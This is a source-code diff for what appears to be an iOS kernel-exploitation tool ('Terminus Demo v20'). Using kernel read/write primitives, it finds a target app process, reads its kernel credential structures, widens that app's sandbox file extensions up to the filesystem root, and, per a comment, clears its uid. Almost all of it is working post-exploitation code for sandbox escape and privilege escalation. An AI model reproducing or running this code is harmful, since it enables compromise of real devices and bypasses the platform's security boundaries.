@@ -821,6 +821,56 @@ static NSString *RCRootRun(KRWInfo info, pid_t target)
 
 // ---- DSH: find the DSH process, widen its sandbox extension, clear its uid
 
+// v20: the pid the DSH bash tool writes into dsh_pid.txt lives in the
+// sandbox's own pid numbering (bash reports pid 1, node/python get high
+// numbers), it is not a kernel pid.  sysctl looks at the kernel's own table
+// and reports the real pid + comm of every process.
+static pid_t RCProcPickDSHFromSysctl(NSMutableString *out)
+{
+    int mib[4] = {CTL_KERN, KERN_PROC, KERN_PROC_ALL, 0};
+    size_t len = 0;
+    if (sysctl(mib, 4, NULL, &len, NULL, 0) != 0 || len == 0) {
+        [out appendFormat:@"[DSH] sysctl size failed errno=%d\n", errno];
+        return -1;
+    }
+    void *buf = malloc(len);
+    if (!buf) return -1;
+    if (sysctl(mib, 4, buf, &len, NULL, 0) != 0) {
+        [out appendFormat:@"[DSH] sysctl failed errno=%d\n", errno];
+        free(buf);
+        return -1;
+    }
+    struct kinfo_proc *kp = (struct kinfo_proc *)buf;
+    size_t n = len / sizeof(struct kinfo_proc);
+    pid_t exact = -1, fuzzy = -1;
+    for (size_t i = 0; i < n; i++) {
+        char name[17] = {0};
+        memcpy(name, kp[i].kp_proc.p_comm, 16);
+        char lower[17];
+        size_t k = 0;
+        for (; k < 16 && name[k]; k++) {
+            char c = name[k];
+            lower[k] = (c >= 'A' && c <= 'Z') ? (char)(c + 32) : c;
+        }
+        lower[k] = 0;
+        pid_t pid = kp[i].kp_proc.p_pid;
+        if (pid <= 0 || pid == getpid()) continue;
+        if (strstr(lower, "dshios")) {
+            [out appendFormat:@"[DSH] sysctl exact pid=%d comm=%s uid=%u\n",
+                pid, name, (unsigned)kp[i].kp_eproc.e_ucred.cr_uid];
+            if (exact < 0) exact = pid;
+        } else if (strstr(lower, "dsh") || strstr(lower, "fish")) {
+            [out appendFormat:@"[DSH] sysctl fuzzy pid=%d comm=%s uid=%u\n",
+                pid, name, (unsigned)kp[i].kp_eproc.e_ucred.cr_uid];
+            if (fuzzy < 0) fuzzy = pid;
+        }
+    }
+    [out appendFormat:@"[DSH] sysctl procs=%zu picked=%d\n", n,
+        (int)(exact > 0 ? exact : fuzzy)];
+    free(buf);
+    return exact > 0 ? exact : fuzzy;
+}
+
 static NSString *RCDshRun(KRWInfo info)
 {
     NSMutableString *out = [NSMutableString string];
@@ -836,35 +886,96 @@ static NSString *RCDshRun(KRWInfo info)
         return out;
     }
 
-    // v17: never walk allproc (thousands of reads).  DSH drops its pid in
-    // <container>/tmp/dsh_pid.txt.
-    NSString *pidPath = [[dshDir stringByAppendingPathComponent:@"tmp"]
-        stringByAppendingPathComponent:@"dsh_pid.txt"];
-    NSString *pidText = [NSString stringWithContentsOfFile:pidPath
-        encoding:NSUTF8StringEncoding error:NULL];
-    pid_t dpid = (pid_t)atoi(pidText.UTF8String);
-    [out appendFormat:@"[DSH] pidfile=%@ pid=%d\n", pidPath, dpid];
-    RCProgress(@"dsh pid=%d", dpid);
-    if (dpid <= 0) {
-        [out appendString:@"FAIL: no dsh pid file\n"];
-        RCProgress(@"dsh fail pid");
+    pid_t dpid = -1;
+    uint64_t proc = 0;
+    uint64_t commProc = 0;
+
+    // Route 1: sysctl gives the real kernel pid/comm of the app process.
+    pid_t sysPid = RCProcPickDSHFromSysctl(out);
+    RCProgress(@"dsh sysctl pid=%d", sysPid);
+    if (sysPid > 0) {
+        NSString *lookupError = nil;
+        proc = RCDuoProcForPIDDetailed(sysPid, info.kernelSlide,
+                                       &lookupError);
+        [out appendFormat:@"[DSH] sysctl pid=%d direct proc=0x%llx err=%@\n",
+            sysPid, proc, lookupError ?: @"-"];
+        if (!proc) {
+            unsigned seen = 0, buckets = 0;
+            proc = RCDuoProcSweepByPID(sysPid, info.kernelSlide, &seen,
+                                       &buckets);
+            [out appendFormat:
+                @"[DSH] sysctl sweep buckets=%u procs=%u proc=0x%llx\n",
+                buckets, seen, proc];
+        }
+        if (proc) dpid = sysPid;
+    }
+
+    // Route 2: scan the kernel process table by comm name.
+    if (!proc) {
+        static const char *const needles[] = {"DshIOS", "Dsh", "Fish"};
+        for (unsigned ni = 0;
+             ni < sizeof needles / sizeof needles[0] && !proc; ni++) {
+            RCDuoProcCandidate cands[8] = {{0}};
+            unsigned m = RCDuoProcScanByName(needles[ni], info.kernelSlide,
+                                             cands, 8);
+            [out appendFormat:@"[DSH] namescan %s matches=%u\n", needles[ni],
+                m];
+            for (unsigned i = 0; i < m && i < 8; i++) {
+                [out appendFormat:
+                    @"[DSH] namescan %s[%u] pid=%d proc=0x%llx comm=%s\n",
+                    needles[ni], i, cands[i].pid, cands[i].proc,
+                    cands[i].name];
+                if (!proc && cands[i].proc && cands[i].pid != getpid()) {
+                    proc = cands[i].proc;
+                    commProc = cands[i].proc;
+                    dpid = cands[i].pid;
+                }
+            }
+        }
+    }
+
+    // Route 3: the old pid-file lookup (sandbox pid space).
+    if (!proc) {
+        NSString *pidPath = [[dshDir stringByAppendingPathComponent:@"tmp"]
+            stringByAppendingPathComponent:@"dsh_pid.txt"];
+        NSString *pidText = [NSString stringWithContentsOfFile:pidPath
+            encoding:NSUTF8StringEncoding error:NULL];
+        pid_t fpid = (pid_t)atoi(pidText.UTF8String);
+        [out appendFormat:@"[DSH] pidfile pid=%d\n", fpid];
+        if (fpid > 0) {
+            NSString *lookupError = nil;
+            proc = RCDuoProcForPIDDetailed(fpid, info.kernelSlide,
+                                           &lookupError);
+            [out appendFormat:@"[DSH] pidfile proc=0x%llx err=%@\n", proc,
+                lookupError ?: @"-"];
+            if (proc) dpid = fpid;
+        }
+    }
+
+    // Still missing: dump every process so the comm names are on record.
+    if (!proc) {
+        RCDuoProcCandidate all[256] = {{0}};
+        unsigned total = 0, buckets = 0;
+        unsigned got = RCDuoProcListAll(info.kernelSlide, all, 256, &total,
+                                        &buckets);
+        [out appendFormat:@"[DSH] listall got=%u total=%u buckets=%u\n", got,
+            total, buckets];
+        RCProgress(@"dsh listall got=%u total=%u buckets=%u", got, total,
+                   buckets);
+        for (unsigned i = 0; i < got; i++) {
+            [out appendFormat:@"proclist pid=%d proc=0x%llx comm=%s\n",
+                all[i].pid, all[i].proc, all[i].name];
+        }
+        [out appendString:RCRootPs()];
+        [out appendString:@"FAIL: DSH process not found\n"];
+        RCProgress(@"dsh fail find");
         return out;
     }
 
-    NSString *lookupError = nil;
-    uint64_t proc = RCDuoProcForPIDDetailed(dpid, info.kernelSlide,
-                                            &lookupError);
-    [out appendFormat:@"[DSH] direct proc=0x%llx err=%@\n", proc,
-        lookupError ?: @"-"];
-    RCProgress(@"dsh direct proc=0x%llx err=%@", proc, lookupError ?: @"-");
-    if (!proc) {
-        unsigned seen = 0, buckets = 0;
-        proc = RCDuoProcSweepByPID(dpid, info.kernelSlide, &seen, &buckets);
-        [out appendFormat:@"[DSH] sweep buckets=%u procs=%u proc=0x%llx\n",
-            buckets, seen, proc];
-        RCProgress(@"dsh sweep buckets=%u procs=%u proc=0x%llx", buckets,
-                   seen, proc);
-        if (!proc) [out appendString:RCRootPs()];
+    if (!commProc) {
+        char nb[17] = {0};
+        if (RCSbxRead(proc + 0x56d, nb, 16))
+            [out appendFormat:@"[DSH] proc comm=%s\n", nb];
     }
     uint64_t ro = proc ? RCSbxPointerStable(proc + 0x18) : 0;
     uint64_t cred = ro ? RCSbxPointerStable(ro + 0x30) : 0;
@@ -881,8 +992,14 @@ static NSString *RCDshRun(KRWInfo info)
 
     RCSbxLocation loc;
     memset(&loc, 0, sizeof loc);
-    if (!RCLocateSandbox(cred, dshDir.fileSystemRepresentation, NO, &loc,
-                         out, @"DSH")) {
+    BOOL located = RCLocateSandbox(cred, dshDir.fileSystemRepresentation, NO,
+                                   &loc, out, @"DSH");
+    if (!located)
+        located = RCLocateSandbox(cred, "/private/var/mobile", NO, &loc, out,
+                                  @"DSH");
+    if (!located)
+        located = RCLocateSandbox(cred, "/", NO, &loc, out, @"DSH");
+    if (!located) {
         [out appendString:@"FAIL: DSH sandbox not found\n"];
         RCProgress(@"dsh fail locate");
         return out;
@@ -893,11 +1010,15 @@ static NSString *RCDshRun(KRWInfo info)
         loc.first.extension, loc.first.path];
     RCProgress(@"dsh located set=0x%llx", loc.set);
 
-    RCExtRecord records[8] = {0};
-    int matches = RCCollectExtensions(loc.set,
-        dshDir.fileSystemRepresentation, NO, records, 8, out, @"DSH", NO);
-    [out appendFormat:@"[DSH] matches=%d\n", matches];
-    for (int i = 0; i < matches && i < 8; i++) {
+    // Widen every file extension on the DSH sandbox label: the app's own
+    // container needs no extension, so the reachable records may only cover
+    // document/picker paths.
+    RCExtRecord records[64] = {0};
+    int matches = RCCollectExtensions(loc.set, "/", NO, records, 64, out,
+                                      @"DSH", NO);
+    [out appendFormat:@"[DSH] wide extensions=%d\n", matches];
+    RCProgress(@"dsh wide matches=%d", matches);
+    for (int i = 0; i < matches && i < 64; i++) {
         uint64_t len = 0;
         RCSbxRead(records[i].lengthAddress, &len, sizeof len);
         [out appendFormat:
@@ -919,10 +1040,10 @@ static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
     int mte = 0;
     size_t mteSize = sizeof mte;
     sysctlbyname("hw.optional.arm.FEAT_MTE", &mte, &mteSize, NULL, 0);
-    [out appendFormat:@"# Terminus Demo v19 kernel commands\n"
+    [out appendFormat:@"# Terminus Demo v20 kernel commands\n"
         @"# base=0x%llx slide=0x%llx caps=0x%llx mte=%d\n",
         info.kernelBase, info.kernelSlide, info.capabilities, mte];
-    RCProgress(@"cmd begin build=v19 mte=%d", mte);
+    RCProgress(@"cmd begin build=v20 mte=%d", mte);
     gRCSbxReadFailures = 0;
     gRCSbxLastReadError = nil;
     NSString *admitError = nil;
